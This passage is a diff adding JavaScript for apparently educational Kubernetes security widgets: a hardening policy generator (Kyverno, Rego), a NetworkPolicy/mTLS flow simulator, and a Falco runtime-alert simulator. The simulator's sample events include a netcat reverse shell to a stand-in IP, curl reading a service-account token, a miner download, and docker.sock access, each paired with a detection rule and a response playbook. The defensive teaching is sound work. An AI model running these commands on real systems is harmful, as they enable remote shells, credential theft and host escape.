+        'apiVersion: kyverno.io/v1',
+        'kind: ClusterPolicy',
+        'metadata:',
+        '  name: enforce-prod-pod-hardening',
+        'spec:',
+        '  validationFailureAction: Enforce',
+        '  background: true',
+        '  rules:'
+      ];
+      if (s.nohost) {
+        L.push('    - name: disallow-privileged-and-hostns');
+        L.push('      match: { any: [{ resources: { kinds: ["Pod"], namespaces: ["prod"] } }] }');
+        L.push('      validate:');
+        L.push('        message: "Pods may not use privileged, hostPID/hostNetwork, or mount docker.sock."');
+        L.push('        pattern:');
+        L.push('          spec:');
+        L.push('            =(hostPID): false');
+        L.push('            =(hostNetwork): false');
+        L.push('            containers: [{ =(securityContext): { =(privileged): false } }]');
+      }
+      if (s.nonroot || s.dropall || s.nope || s.rofs || s.seccomp) {
+        L.push('    - name: require-pss-restricted-container');
+        L.push('      match: { any: [{ resources: { kinds: ["Pod"], namespaces: ["prod"] } }] }');
+        L.push('      validate:');
+        L.push('        message: "Pods must satisfy the active PSS Restricted securityContext."');
+        L.push('        pattern:');
+        L.push('          spec:');
+        if (s.seccomp) L.push('            securityContext: { seccompProfile: { type: RuntimeDefault } }');
+        L.push('            containers:');
+        L.push('              - securityContext:');
+        if (s.nonroot) L.push('                  runAsNonRoot: true');
+        if (s.nope) L.push('                  allowPrivilegeEscalation: false');
+        if (s.rofs) L.push('                  readOnlyRootFilesystem: true');
+        if (s.dropall) L.push('                  capabilities: { drop: ["ALL"] }');
+      }
+      if (s.digest) {
+        L.push('    - name: require-image-digest');
+        L.push('      match: { any: [{ resources: { kinds: ["Pod"], namespaces: ["prod"] } }] }');
+        L.push('      validate:');
+        L.push('        message: "Production images must be pinned with an @sha256 digest."');
+        L.push('        pattern: { spec: { containers: [{ image: "*@sha256:*" }] } }');
+      }
+      if (L.length === 8) L.push('    # [EMPTY] Enable controls above to generate Kyverno rules.');
+      return L.join('\n');
+    }
+
+    function buildRegoPolicy(s) {
+      var L = ['package kubernetes.admission.prod_hardening', ''];
+      if (s.nohost) {
+        L.push('deny[msg] {');
+        L.push('  c := input.request.object.spec.containers[_]');
+        L.push('  c.securityContext.privileged == true');
+        L.push('  msg := sprintf("DENIED: container %v uses privileged:true", [c.name])');
+        L.push('}', '');
+      }
+      if (s.nonroot) {
+        L.push('deny[msg] {');
+        L.push('  not input.request.object.spec.securityContext.runAsNonRoot == true');
+        L.push('  msg := "DENIED: spec.securityContext.runAsNonRoot must be true"');
+        L.push('}', '');
+      }
+      if (s.dropall) {
+        L.push('deny[msg] {');
+        L.push('  c := input.request.object.spec.containers[_]');
+        L.push('  not "ALL" in c.securityContext.capabilities.drop');
+        L.push('  msg := sprintf("DENIED: container %v must drop ALL capabilities", [c.name])');
+        L.push('}', '');
+      }
+      if (s.nope) {
+        L.push('deny[msg] {');
+        L.push('  c := input.request.object.spec.containers[_]');
+        L.push('  c.securityContext.allowPrivilegeEscalation != false');
+        L.push('  msg := sprintf("DENIED: allowPrivilegeEscalation must be false (%v)", [c.name])');
+        L.push('}', '');
+      }
+      if (s.digest) {
+        L.push('deny[msg] {');
+        L.push('  c := input.request.object.spec.containers[_]');
+        L.push('  not contains(c.image, "@sha256:")');
+        L.push('  msg := sprintf("DENIED: image %v must use an @sha256: digest", [c.image])');
+        L.push('}');
+      }
+      if (L.length <= 2) L.push('# [EMPTY] Check hardening controls to generate OPA Rego rules.');
+      return L.join('\n');
+    }
+
+    function update() {
+      var s = {}, score = 100;
+      for (var i = 0; i < CTRLS.length; i++) {
+        var el = document.getElementById(CTRLS[i].id);
+        if (!el) return;
+        s[CTRLS[i].key] = el.checked;
+        if (el.checked) score -= CTRLS[i].weight;
+        var card = el.closest('.pc2-ctrl-card');
+        if (card) card.classList.toggle('on', el.checked);
+      }
+
+      var isRestricted = s.nonroot && s.dropall && s.nope && s.seccomp && s.nohost;
+      var isBaseline = s.nohost;
+      var pssText = isRestricted ? 'PSS: RESTRICTED' : (isBaseline ? 'PSS: BASELINE' : 'PSS: PRIVILEGED');
+      var pssCls = isRestricted ? 'cs-badge-green' : (isBaseline ? 'cs-badge-amber' : 'cs-badge-red');
+
+      var color = '#f87171', rCls = 'cs-badge-red', rLbl = 'CRITICAL';
+      var sum = 'Critical risk: vulnerable to direct container escape to the host node and full lateral movement.';
+      if (score === 0) {
+        color = '#4ade80'; rCls = 'cs-badge-green'; rLbl = 'HARDENED';
+        sum = 'Fully satisfies PSS Restricted, least-privilege RBAC, immutable digest pinning, and resource limits.';
+      } else if (score <= 22) {
+        color = '#60a5fa'; rCls = 'cs-badge-blue'; rLbl = 'LOW';
+        sum = 'Strong posture; enable the remaining controls to pass 100% of production audits.';
+      } else if (score <= 52) {
+        color = '#f59e0b'; rCls = 'cs-badge-amber'; rLbl = 'MEDIUM';
+        sum = 'Basic baseline satisfied, but not yet fully compliant with PSS Restricted.';
+      }
+
+      var sEl = document.getElementById('pc2_k8s_score');
+      sEl.textContent = String(score);
+      sEl.style.color = color;
+      var rb = document.getElementById('pc2_k8s_risk_badge');
+      rb.className = rCls; rb.textContent = rLbl;
+      var pb = document.getElementById('pc2_k8s_pss_badge');
+      pb.className = pssCls; pb.textContent = pssText;
+      var m = document.getElementById('pc2_k8s_meter');
+      m.style.width = score + '%'; m.style.background = color;
+      document.getElementById('pc2_k8s_summary').textContent = sum;
+
+      var out = activeTab === 'pod' ? buildPodYaml(s) :
+                activeTab === 'rbac' ? buildRbacYaml(s) :
+                activeTab === 'kyverno' ? buildKyvernoYaml(s) : buildRegoPolicy(s);
+      document.getElementById('pc2_k8s_out').textContent = out;
+    }
+
+    function applyPreset(arr) {
+      for (var i = 0; i < CTRLS.length; i++) {
+        var el = document.getElementById(CTRLS[i].id);
+        if (el) el.checked = !!arr[i];
+      }
+      update();
+    }
+
+    for (var i = 0; i < CTRLS.length; i++) {
+      var c = document.getElementById(CTRLS[i].id);
+      if (c) c.addEventListener('change', update);
+    }
+    var pv = document.getElementById('pc2_k8s_preset_vuln');
+    var pb = document.getElementById('pc2_k8s_preset_base');
+    var ph = document.getElementById('pc2_k8s_preset_hard');
+    if (pv) pv.addEventListener('click', function () { applyPreset([false,false,false,false,false,false,false,false]); });
+    if (pb) pb.addEventListener('click', function () { applyPreset([true,false,false,true,false,true,false,false]); });
+    if (ph) ph.addEventListener('click', function () { applyPreset([true,true,true,true,true,true,true,true]); });
+
+    var tBtns = document.querySelectorAll('#pc2_k8s_tabs .cs-pill-btn');
+    for (var t = 0; t < tBtns.length; t++) {
+      tBtns[t].addEventListener('click', function () {
+        activeTab = this.getAttribute('data-tab');
+        for (var k = 0; k < tBtns.length; k++) tBtns[k].classList.toggle('active', tBtns[k] === this);
+        update();
+      });
+    }
+
+    var copyBtn = document.getElementById('pc2_k8s_copy');
+    if (copyBtn) {
+      copyBtn.addEventListener('click', function () {
+        var txt = document.getElementById('pc2_k8s_out').textContent;
+        function ok(msg) {
+          copyBtn.textContent = msg;
+          setTimeout(function () { copyBtn.textContent = 'Copy Output'; }, 1800);
+        }
+        if (navigator.clipboard && typeof navigator.clipboard.writeText === 'function') {
+          navigator.clipboard.writeText(txt).then(function () { ok('Copied!'); }, function () { ok('Select manually'); });
+        } else {
+          ok('Select manually');
+        }
+      });
+    }
+    applyPreset([false,false,false,false,false,false,false,false]);
+  })();
+
+  /* ══════════════════════════════════════════════════════════════════ */
+  /* 2.4A — K8s NetworkPolicy & mTLS Packet Flow Canvas Simulator       */
+  /* ══════════════════════════════════════════════════════════════════ */
+  (function initNetSim() {
+    var srcEl = document.getElementById('pc2_net_src');
+    var dstEl = document.getElementById('pc2_net_dst');
+    if (!srcEl || !dstEl) return;
+
+    var NODES = {
+      ingress: { x: 88,  y: 78,  label: 'ingress-gw',   ns: 'ns: ingress',     col: '#a78bfa' },
+      web:     { x: 280, y: 78,  label: 'web-frontend', ns: 'ns: prod',        col: '#60a5fa' },
+      api:     { x: 472, y: 78,  label: 'order-api',    ns: 'ns: prod',        col: '#2dd4bf' },
+      db:      { x: 668, y: 66,  label: 'postgres-db',  ns: 'ns: data',        col: '#4ade80' },
+      rogue:   { x: 184, y: 176, label: 'rogue-debug',  ns: 'ns: dev (NO mTLS)', col: '#f87171' },
+      pay:     { x: 472, y: 176, label: 'payments-svc', ns: 'ns: pci',         col: '#f59e0b' },
+      dns:     { x: 668, y: 176, label: 'kube-dns',     ns: 'ns: kube-system', col: '#94a3b8' }
+    };
+
+    function evaluate() {
+      var src = srcEl.value;
+      var dstFull = dstEl.value;
+      var dst = dstFull.split(':')[0];
+      var port = dstFull.split(':')[1];
+      var denyAll = document.getElementById('pc2_np_deny').checked;
+      var allowDns = document.getElementById('pc2_np_dns').checked;
+      var allowWeb = document.getElementById('pc2_np_web').checked;
+      var allowDb = document.getElementById('pc2_np_db').checked;
+      var mtls = document.getElementById('pc2_np_mtls').checked;
+
+      var allowed = true, badge = 'ALLOW (PLAINTEXT)', vCls = 'allow', reason = '', yaml = '';
+
+      if (src === dst) {
+        return { src: src, dst: dst, port: port, allowed: true, vCls: 'allow', badge: 'LOOPBACK', reason: 'Loopback traffic inside the same pod is always permitted by the pod kernel.', yaml: '# Localhost traffic (127.0.0.1) does not traverse inter-pod NetworkPolicies.' };
+      }
+
+      if (denyAll) {
+        allowed = false;
+        if (dst === 'dns' && allowDns) { allowed = true; reason = 'Allowed by Egress rule allow-kube-dns (UDP/53 to namespace kube-system).'; }
+        else if (allowWeb && ((src === 'ingress' && dst === 'web') || (src === 'web' && dst === 'api'))) {
+          allowed = true; reason = 'Passed Ingress/Egress NetworkPolicy rule allow-web-api on TCP/8080.';
+        } else if (allowDb && src === 'api' && dst === 'db') {
+          allowed = true; reason = 'Passed dedicated NetworkPolicy rule order-api (ns: prod) -> postgres-db (ns: data) TCP/5432.';
+        } else {
+          vCls = 'drop'; badge = 'DROP (NETPOL)';
+          reason = 'BLOCKED at L3/L4! default-deny is active and no allowlist rule matches ' + src + ' -> ' + dst + ':' + port + '.';
+          yaml = '# Packet dropped in CNI eBPF/iptables (Calico / Cilium):\napiVersion: networking.k8s.io/v1\nkind: NetworkPolicy\nmetadata: { name: default-deny-all }\nspec:\n  podSelector: {}\n  policyTypes: ["Ingress", "Egress"]';
+        }
+      } else {
+        reason = 'WARNING: default-deny is DISABLED! Kubernetes flat networking forwards traffic across every namespace.';
+        vCls = 'warn'; badge = 'ALLOW (FLAT!)';
+      }
+
+      if (allowed && mtls && dst !== 'dns') {
+        if (src === 'rogue') {
+          allowed = false; vCls = 'drop'; badge = 'REJECT (mTLS)';
+          reason = 'BLOCKED by L7 mTLS STRICT! Even though L3/L4 is open, pod rogue-debug (ns: dev) lacks a valid SPIFFE certificate trusted by the mesh!';
+          yaml = 'apiVersion: security.istio.io/v1\nkind: PeerAuthentication\nmetadata: { name: strict-mtls }\nspec:\n  mtls: { mode: STRICT }  # Rejects plaintext / requests without a SPIFFE cert!';
+        } else {
+          vCls = 'allow'; badge = 'ALLOW (mTLS)';
+          reason += ' Encrypted & mutually authenticated via SPIFFE: spiffe://cluster.local/ns/' + (src === 'ingress' ? 'ingress' : 'prod') + '/sa/' + src + '.';
+          yaml = 'apiVersion: networking.k8s.io/v1\nkind: NetworkPolicy\nmetadata: { name: allow-' + src + '-to-' + dst + ' }\nspec:\n  podSelector: { matchLabels: { app: ' + dst + ' } }\n  ingress:\n    - from: [{ podSelector: { matchLabels: { app: ' + src + ' } } }]\n      ports: [{ protocol: TCP, port: ' + port + ' }]';
+        }
+      } else if (allowed && !yaml) {
+        yaml = dst === 'dns'
+          ? 'egress:\n  - to: [{ namespaceSelector: { matchLabels: { kubernetes.io/metadata.name: kube-system } } }]\n    ports: [{ protocol: UDP, port: 53 }]'
+          : '# Recommendation: enable default-deny + Service Mesh mTLS STRICT to eliminate plaintext traffic!';
+      }
+
+      return { src: src, dst: dst, port: port, allowed: allowed, vCls: vCls, badge: badge, reason: reason, yaml: yaml };
+    }
+
+    function draw(res) {
+      var cv = document.getElementById('pc2_net_canvas');
+      if (!cv) return;
+      var info = ensureCanvasDPI(cv, 760, 232);
+      var ctx = info.ctx, W = info.W, H = info.H;
+      ctx.clearRect(0, 0, W, H);
+      ctx.fillStyle = '#090b10';
+      ctx.fillRect(0, 0, W, H);
+
+      ctx.font = '600 10px "IBM Plex Mono", monospace';
+      ctx.fillStyle = '#5eead4';
+      ctx.fillText('POD-TO-POD TOPOLOGY: L3/L4 NETWORKPOLICY + L7 mTLS SPIFFE', 16, 20);
+
+      // Draw namespace boxes faint
+      ctx.strokeStyle = 'rgba(148,163,184,0.22)';
+      ctx.lineWidth = 1;
+      roundRect(ctx, 212, 34, 330, 86, 8); ctx.stroke();
+      ctx.fillStyle = 'rgba(96,165,250,0.65)';
+      ctx.font = '600 8.5px "IBM Plex Mono", monospace';
+      ctx.fillText('ns: prod', 220, 46);
+
+      // Draw active edge
+      var a = NODES[res.src], b = NODES[res.dst];
+      if (a && b && res.src !== res.dst) {
+        ctx.beginPath();
+        ctx.moveTo(a.x, a.y);
+        ctx.lineTo(b.x, b.y);
+        ctx.strokeStyle = res.allowed ? '#4ade80' : '#f87171';
+        ctx.lineWidth = 3;
+        if (!res.allowed) ctx.setLineDash([7, 5]);
+        ctx.stroke();
+        ctx.setLineDash([]);
+
+        var mx = (a.x + b.x) / 2, my = (a.y + b.y) / 2;
+        roundRect(ctx, mx - 54, my - 12, 108, 22, 6);
+        ctx.fillStyle = res.allowed ? '#14532d' : '#451a1a';
+        ctx.fill();
+        ctx.strokeStyle = res.allowed ? '#4ade80' : '#f87171';
+        ctx.lineWidth = 1.4;
+        ctx.stroke();
+        ctx.fillStyle = res.allowed ? '#bbf7d0' : '#fecaca';
+        ctx.font = '700 9px "IBM Plex Mono", monospace';
+        ctx.textAlign = 'center';
+        ctx.fillText(res.allowed ? 'ALLOW :' + res.port : 'X DROP :' + res.port, mx, my + 2.5);
+        ctx.textAlign = 'left';
+      }
+
+      // Draw pod nodes
+      var keys = Object.keys(NODES);
+      for (var i = 0; i < keys.length; i++) {
+        var k = keys[i], n = NODES[k];
+        var isEnd = (k === res.src || k === res.dst);
+        roundRect(ctx, n.x - 62, n.y - 24, 124, 48, 8);
+        ctx.fillStyle = isEnd ? '#1e2436' : '#12151f';
+        ctx.fill();
+        ctx.strokeStyle = n.col;
+        ctx.lineWidth = isEnd ? 2.4 : 1.2;
+        ctx.stroke();
+
+        ctx.fillStyle = '#f8fafc';
+        ctx.font = '700 10px "IBM Plex Mono", monospace';
+        ctx.textAlign = 'center';
+        ctx.fillText(n.label, n.x, n.y - 3);
+        ctx.fillStyle = '#94a3b8';
+        ctx.font = '500 8.2px "IBM Plex Mono", monospace';
+        ctx.fillText(n.ns, n.x, n.y + 12);
+      }
+      ctx.textAlign = 'left';
+    }
+
+    function run() {
+      var res = evaluate();
+      draw(res);
+      var vb = document.getElementById('pc2_net_verdict');
+      var bg = document.getElementById('pc2_net_badge');
+      vb.className = 'pc2-verdict ' + res.vCls;
+      bg.className = res.vCls === 'allow' ? 'cs-badge-green' : (res.vCls === 'warn' ? 'cs-badge-amber' : 'cs-badge-red');
+      bg.textContent = res.badge;
+      document.getElementById('pc2_net_reason').textContent = res.reason;
+      document.getElementById('pc2_net_yaml').textContent = res.yaml;
+    }
+
+    var els = [srcEl, dstEl,
+      document.getElementById('pc2_np_deny'),
+      document.getElementById('pc2_np_dns'),
+      document.getElementById('pc2_np_web'),
+      document.getElementById('pc2_np_db'),
+      document.getElementById('pc2_np_mtls')];
+    for (var i = 0; i < els.length; i++) els[i].addEventListener('change', run);
+    document.getElementById('pc2_net_send').addEventListener('click', run);
+    run();
+  })();
+
+  /* ══════════════════════════════════════════════════════════════════ */
+  /* 2.4B — Falco 0.45.2 modern_ebpf Runtime Alert Simulator            */
+  /* ══════════════════════════════════════════════════════════════════ */
+  (function initFalco() {
+    var EV = {
+      shell: {
+        title: 'Terminal shell in container — kubectl exec /bin/sh in namespace prod',
+        mitre: 'MITRE T1609 · Container Exec',
+        sys: 'driver: modern_ebpf (CO-RE)\nevent:  execve(filename="/bin/sh", args=["-i"])\nproc:   sh (pid=4821, ppid=runc-exec, uid=10001)\nk8s:    ns=prod pod=order-api-7f8d9 container=webapp\nimage:  ghcr.io/example-corp/webapp@sha256:0000example',
+        rule: '- rule: Terminal shell in container\n  desc: Alert when an interactive shell spawns in a prod container\n  condition: >\n    spawned_process and container and\n    proc.name in (sh, bash, ash, zsh) and\n    k8s.ns.name = "prod"\n  priority: WARNING\n  tags: [container, shell, mitre_execution]',
+        json: '{\n  "rule": "Terminal shell in container",\n  "priority": "Warning",\n  "output_fields": { "k8s.ns.name": "prod", "k8s.pod.name": "order-api-7f8d9", "proc.cmdline": "sh -i" }\n}\n# SOC Playbook: Confirm change/debug ticket. If unauthorized -> isolate via NetworkPolicy, dump kube-apiserver audit logs, rotate pod secrets.'
+      },
+      token: {
+        title: 'Read K8s ServiceAccount Token Outside Allowed Process',
+        mitre: 'MITRE T1528 · Steal App Token',
+        sys: 'driver: modern_ebpf (CO-RE)\nevent:  openat(fd=-1, name="/var/run/secrets/kubernetes.io/serviceaccount/token", flags=O_RDONLY)\nproc:   curl (pid=5102, pcmdline="sh -i", uid=10001)\nk8s:    ns=prod pod=web-frontend-6c412 container=frontend',
+        rule: '- rule: Read K8s ServiceAccount Token Outside App\n  desc: Non-allowlisted process reading the K8s API JWT token\n  condition: >\n    open_read and container and\n    fd.name startswith /var/run/secrets/kubernetes.io/serviceaccount and\n    not proc.name in (app, envoy, vault-agent)\n  priority: CRITICAL\n  tags: [k8s, credential_access]',
+        json: '{\n  "rule": "Read K8s ServiceAccount Token Outside App",\n  "priority": "Critical",\n  "output_fields": { "fd.name": ".../serviceaccount/token", "proc.name": "curl", "k8s.pod.name": "web-frontend-6c412" }\n}\n# SOC Playbook: Set automountServiceAccountToken=false, review audit logs for API calls by that SA, revoke & rebuild the pod!'
+      },
+      bin: {
+        title: 'Write Below Binary Dir — Drop Malware/Backdoor to /usr/local/bin',
+        mitre: 'MITRE T1105 · Ingress Tool Transfer',
+        sys: 'driver: modern_ebpf (CO-RE)\nevent:  openat(name="/tmp/xmrig", flags=O_WRONLY|O_CREAT, mode=0755)\nproc:   wget (uid=10001, cap_eff=0)\nk8s:    ns=prod pod=report-worker-2a9b1',
+        rule: '- rule: Write below binary dir or executable tmp drop\n  desc: Binary file write inside an immutable production container\n  condition: >\n    open_write and container and\n    (fd.name startswith /bin or fd.name startswith /usr/local/bin or fd.name endswith .elf)\n  priority: ERROR\n  tags: [filesystem, persistence, mitre_persistence]',
+        json: '{\n  "rule": "Write below binary dir or executable tmp drop",\n  "priority": "Error",\n  "output_fields": { "fd.name": "/tmp/xmrig", "proc.name": "wget", "k8s.ns.name": "prod" }\n}\n# SOC Playbook: Quarantine the pod (do not delete immediately!), capture dropper SHA256 hash, check read-only rootfs & noexec on /tmp.'
+      },
+      rev: {
+        title: 'Outbound Reverse Shell / Crypto-Miner Port Connection',
+        mitre: 'MITRE T1071 · C2 Channel',
+        sys: 'driver: modern_ebpf (CO-RE)\nevent:  connect(fd=7, tuple="10.244.2.15:49210->198.51.100.88:4444", proto=tcp)\nproc:   nc (cmdline="nc -e /bin/sh 198.51.100.88 4444")\nk8s:    ns=prod pod=order-api-7f8d9',
+        rule: '- rule: Outbound Connection to C2 or Mining Port\n  desc: Outbound connection from a container to an anomalous port (4444/3333/14444)\n  condition: >\n    outbound and container and\n    fd.rport in (4444, 3333, 14444, 5555) and\n    not proc.name in (approved_proxy)\n  priority: CRITICAL\n  tags: [network, c2, cryptomining]',
+        json: '{\n  "rule": "Outbound Connection to C2 or Mining Port",\n  "priority": "Critical",\n  "output_fields": { "fd.sip": "10.244.2.15", "fd.rip": "198.51.100.88", "fd.rport": 4444 }\n}\n# SOC Playbook: Cut egress via quarantine NetworkPolicy, block IP at Egress Firewall, investigate initial RCE in ALB/app logs.'
+      },
+      sock: {
+        title: 'Sensitive Host Mount / Access to /var/run/docker.sock',
+        mitre: 'MITRE T1611 · Escape to Host',
+        sys: 'driver: modern_ebpf (CO-RE)\nevent:  connect(fd=3, unix_socket="/var/run/docker.sock")\nproc:   curl (cmdline="curl --unix-socket /var/run/docker.sock http://localhost/containers/json")\nk8s:    ns=ci-runner pod=build-job-9f11a',
+        rule: '- rule: Contact Docker/Containerd Socket From Container\n  desc: Attempt to contact host runtime daemon socket from inside a pod\n  condition: >\n    container and (fd.name = /var/run/docker.sock or fd.name = /run/containerd/containerd.sock)\n  priority: CRITICAL\n  tags: [container_escape, mitre_privilege_escalation]',
+        json: '{\n  "rule": "Contact Docker/Containerd Socket From Container",\n  "priority": "Critical",\n  "output_fields": { "fd.name": "/var/run/docker.sock", "k8s.ns.name": "ci-runner" }\n}\n# SOC Playbook: Treat the HOST NODE as compromised! Cordon & drain the node, rotate every secret on that node, audit new containers!'
+      },
+      pkg: {
+        title: 'Launch Package Management Process in Production Container',
+        mitre: 'MITRE T1046 · Recon / Tooling',
+        sys: 'driver: modern_ebpf (CO-RE)\nevent:  execve(filename="/sbin/apk", args=["add", "nmap"])\nproc:   apk (uid=0, container=legacy-api)\nk8s:    ns=prod pod=legacy-api-3d8e2',
+        rule: '- rule: Launch Package Management Process in Container\n  desc: Installing new tools (apt/apk/yum) inside a running container\n  condition: >\n    spawned_process and container and\n    proc.name in (apt, apt-get, apk, yum, dnf, pip, npm)\n  priority: WARNING\n  tags: [immutable_infra, defense_evasion]',
+        json: '{\n  "rule": "Launch Package Management Process in Container",\n  "priority": "Warning",\n  "output_fields": { "proc.cmdline": "apk add nmap", "k8s.pod.name": "legacy-api-3d8e2" }\n}\n# SOC Playbook: Sign of attacker living-off-the-land or manual drift. Migrate to non-root Distroless images without a package manager!'
+      }
+    };
+
+    function render(key) {
+      var e = EV[key];
+      if (!e) return;
+      document.getElementById('pc2_f_title').textContent = e.title;
+      document.getElementById('pc2_f_mitre').textContent = e.mitre;
+      document.getElementById('pc2_f_syscall').textContent = e.sys;
+      document.getElementById('pc2_f_rule').textContent = e.rule;
+      document.getElementById('pc2_f_json').textContent = e.json;
+      var btns = document.querySelectorAll('#pc2_falco_grid .pc2-alert-btn');
+      for (var i = 0; i < btns.length; i++) btns[i].classList.toggle('active', btns[i].getAttribute('data-ev') === key);
+    }
+
+    var btns = document.querySelectorAll('#pc2_falco_grid .pc2-alert-btn');
+    for (var i = 0; i < btns.length; i++) btns[i].addEventListener('click', function () { render(this.getAttribute('data-ev')); });
+    render('shell');
+  })();
+})();
+</script>
+</section>
